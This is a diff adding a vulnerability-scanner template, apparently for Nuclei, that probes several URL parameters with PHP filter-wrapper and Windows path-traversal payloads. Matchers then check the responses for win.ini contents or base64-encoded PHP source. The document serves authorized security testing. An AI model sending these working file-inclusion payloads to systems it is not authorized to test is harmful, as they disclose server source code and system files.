@@ -1,0 +1,32 @@
+id: generic-lfi-php-wrapper
+info:
+  name: Local File Inclusion via PHP Filter & Windows Paths
+  author: sec-agi
+  severity: high
+  description: Detects PHP stream wrapper and Windows path traversal vulnerabilities across target-agnostic file parameters.
+  tags: lfi,dast,php,windows,traversal
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}?file=php://filter/convert.base64-encode/resource=index.php"
+      - "{{BaseURL}}?file=../../../../windows/win.ini"
+      - "{{BaseURL}}?page=php://filter/convert.base64-encode/resource=index.php"
+      - "{{BaseURL}}?page=../../../../windows/win.ini"
+      - "{{BaseURL}}?path=php://filter/convert.base64-encode/resource=index.php"
+      - "{{BaseURL}}?item=php://filter/convert.base64-encode/resource=index.php"
+      - "{{BaseURL}}?include=php://filter/convert.base64-encode/resource=index.php"
+    matchers-condition: or
+    matchers:
+      - type: regex
+        regex:
+          - "\\[fonts\\]"
+          - "\\[extensions\\]"
+          - "for 16-bit app support"
+        part: body
+      - type: word
+        words:
+          - "PD9waHA"
+          - "PCFET0NUWVBF"
+          - "PGh0bWw"
+        part: body
